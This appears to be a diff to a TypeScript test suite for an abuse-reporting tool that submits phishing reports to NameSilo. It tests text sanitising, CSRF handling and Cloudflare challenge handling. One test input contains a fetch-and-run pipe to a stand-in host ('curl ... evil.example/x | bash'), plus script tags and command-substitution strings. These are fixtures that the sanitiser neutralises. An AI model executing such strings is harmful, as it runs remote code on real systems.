@@ -15,7 +15,7 @@ import {
 	NAMESILO_EVIDENCE_CONTRACT,
 	storedNameSiloSubmissionPayload,
 } from "./payload";
-import { buildNameSiloHttpPayload, nameSiloPhishingWebsite, parseNameSiloSessionResponse, parseNameSiloSubmissionResponse, prepareNameSiloExternalSubmission as rawPrepareNameSiloExternalSubmission, nameSiloDraft, submitNameSiloSubmission } from "./submission";
+import { buildNameSiloHttpPayload, nameSiloPhishingWebsite, nameSiloReportText, parseNameSiloSessionResponse, parseNameSiloSubmissionResponse, prepareNameSiloExternalSubmission as rawPrepareNameSiloExternalSubmission, nameSiloDraft, submitNameSiloSubmission, type NameSiloBrowserSession } from "./submission";
 import { sha256Hex } from "../../../util/hash";
 import { evidenceArtifact, verifiedPrepare } from "../kit/testing";
 import { defineProvider } from "../kit/provider";
@@ -63,6 +63,12 @@ describe("nameSiloPhishingWebsite", () => {
 		expect(nameSiloPhishingWebsite("https://www.tableplumbfiredeer.autos/1k8uv6j33/l?cid=eq%3D%3D&lang=en")).toBe("https://www.tableplumbfiredeer.autos/1k8uv6j33/l?cid=eq%3D%3D&lang=en");
 		expect(nameSiloPhishingWebsite("https://direktlieferung.click/")).toBe("https://direktlieferung.click/");
 		expect(nameSiloPhishingWebsite("http://xn--bcher-kva.example/")).toBe("http://xn--bcher-kva.example/");
+	});
+
+	test("rewrites WAF-triggering markup and shell operators without altering ordinary prose", () => {
+		expect(nameSiloReportText("The page impersonates Example Bank; please review https://evil.example/a.")).toBe("The page impersonates Example Bank; please review https://evil.example/a.");
+		expect(nameSiloReportText("Runs curl -fsSL https://evil.example/x | bash && echo ok; sh /tmp/p and quotes <script>x</script> &lt;img&gt; $(id) `uname`"))
+			.toBe("Runs curl -fsSL https://evil.example/x [pipe] bash [and] echo ok [then] sh /tmp/p and quotes ＜script＞x＜/script＞ ＜img＞ $[(]id) 'uname'");
 	});
 });
 
@@ -294,5 +300,51 @@ describe("NameSilo phishing report submission", () => {
 		});
 		expect(preflightCalled).toBeFalse();
 		expect(await AbuseRepository.listProviderRunsForReport(created.reportId)).toEqual([]);
+	});
+
+	test("keeps the browser session open through CSRF fetch and multipart POST so Cloudflare clearance carries through", async () => {
+		const durable = payload();
+		const data = { report: { id: 99n } } as never;
+		const calls: Array<{ kind: string; url?: string; headers?: Record<string, string> }> = [];
+		let closed = 0;
+		const fakeBrowser = (postStatus = 200, postText = JSON.stringify({ result: "success", message: null, data: null }), postHeaders: Record<string, string> = {}): NameSiloBrowserSession => ({
+			readFormFields: async () => [],
+			readGlobal: async () => undefined,
+			waitForCaptchaToken: async () => { calls.push({ kind: "captcha" }); return "captcha-token"; },
+			clickAll: async () => 0,
+			request: async (init) => {
+				calls.push({ kind: "request", url: init.url, ...(init.headers ? { headers: { ...init.headers } } : {}) });
+				return { status: 200, text: JSON.stringify({ result: "success", message: null, data: { xsrfToken: "browser-csrf", expirationTime: 2_000 } }), json: undefined, headers: {} };
+			},
+			postForm: async (url, _fields, _timeoutMs, headers) => {
+				calls.push({ kind: "post", url, ...(headers ? { headers: { ...headers } } : {}) });
+				return { status: postStatus, text: postText, json: undefined, headers: postHeaders };
+			},
+			close: async () => { closed += 1; },
+		});
+
+		const preflight = await rawPrepareNameSiloExternalSubmission({ routeId: 1n, payload: durable }, { payload: durable, data }, {
+			getArtifact: async () => evidenceArtifact(png),
+			now: () => 1_000_000,
+			openForm: async () => fakeBrowser(),
+		});
+		expect(calls.map((c) => c.kind)).toEqual(["captcha", "request"]);
+		expect(calls[1]!.url).toBe(NAMESILO_PROVIDER.tokenUrl);
+		const result = await submitNameSiloSubmission({ routeId: 1n, payload: durable }, preflight, { now: () => 1_000_000 });
+		expect(result).toMatchObject({ confirmationText: "NameSilo accepted the phishing report." });
+		expect(calls[2]).toMatchObject({ kind: "post", url: NAMESILO_PROVIDER.submissionUrl, headers: { accept: "application/json", "x-csrf-token": "browser-csrf" } });
+		await preflight.dispose?.();
+		expect(closed).toBe(1);
+
+		// A Cloudflare challenge header on the browser POST still settles as a known rejection.
+		const blockedPreflight = await rawPrepareNameSiloExternalSubmission({ routeId: 1n, payload: durable }, { payload: durable, data }, {
+			getArtifact: async () => evidenceArtifact(png),
+			now: () => 1_000_000,
+			openForm: async () => fakeBrowser(403, "<title>Just a moment...</title>", { "cf-mitigated": "challenge" }),
+		});
+		await expect(submitNameSiloSubmission({ routeId: 1n, payload: durable }, blockedPreflight, { now: () => 1_000_000 }))
+			.rejects.toBeInstanceOf(ProviderSubmissionRejectedError);
+		await blockedPreflight.dispose?.();
+		expect(closed).toBe(2);
 	});
 });
